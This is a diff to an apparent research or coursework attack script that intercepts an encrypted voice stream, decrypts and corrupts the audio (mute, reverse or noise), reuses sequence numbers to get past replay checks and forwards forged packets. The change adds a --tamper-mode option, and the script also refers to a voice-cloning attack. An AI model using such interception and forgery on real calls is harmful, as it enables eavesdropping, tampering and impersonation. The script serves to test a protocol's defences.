@@ -65,15 +65,13 @@ except ImportError:
     ClipPlayer = None  # voice_clone attack simply won't be available
 
 
-def tamper(raw_pcm: bytes) -> bytes:
+def tamper(raw_pcm: bytes, choice: str = "noise") -> bytes:
     """
     Actively corrupt a chunk of decrypted PCM audio before it is
     re-encrypted and forwarded. Several options are given below -- pick
     whichever makes the most convincing before/after waveform for your
     report; "mute" is the clearest in a waveform screenshot.
     """
-    #choice = "mute"  # we can change it to "reverse" or "noise"
-    choice = "noise"
     if choice == "mute":
         return b"\x00" * len(raw_pcm)
     if choice == "reverse":
@@ -85,7 +83,8 @@ def tamper(raw_pcm: bytes) -> bytes:
 
 def run(attack: str, listen_port: int, receiver_ip: str, receiver_port: int,
         clip_path: str = "logs/cloned.wav",
-        voice_source: str = "live", mic_device_index: int | None = None) -> None:
+        voice_source: str = "live", mic_device_index: int | None = None,
+        tamper_mode: str = "noise") -> None:
     listener = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     listener.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
     listener.bind(("0.0.0.0", listen_port))
@@ -213,7 +212,7 @@ def run(attack: str, listen_port: int, receiver_ip: str, receiver_port: int,
                     # The incoming seq is REUSED, otherwise the receiver's
                     # replay check would drop the forged packet.
                     plain = crypto.aes_decrypt(aes_key, nonce, ciphertext)
-                    forged_plain = tamper(plain)
+                    forged_plain = tamper(plain, tamper_mode)
                     new_nonce, new_ciphertext = crypto.aes_encrypt(aes_key, forged_plain)
                     new_tag = crypto.packet_tag(aes_key, seq, new_nonce, new_ciphertext)
                     receiver_sock.sendall(crypto.pack_packet(seq, new_nonce, new_tag, new_ciphertext))
@@ -280,8 +279,12 @@ if __name__ == "__main__":
                          help="PyAudio input device index to read from in --voice-source live "
                               "mode (run voice_clone/devices.py to find it). "
                               "Omit to use the system default input device.")
+    parser.add_argument("--tamper-mode", choices=["mute", "reverse", "noise"], default="noise",
+                         help="--attack active only (weak mode): which audio corruption to "
+                              "apply. mute = silence, reverse = reverse each chunk, "
+                              "noise = random static (default).")
     args = parser.parse_args()
 
     os.makedirs("logs", exist_ok=True)
     run(args.attack, args.listen_port, args.receiver_ip, args.receiver_port,
-        args.clip, args.voice_source, args.mic_device_index)
+        args.clip, args.voice_source, args.mic_device_index, args.tamper_mode)
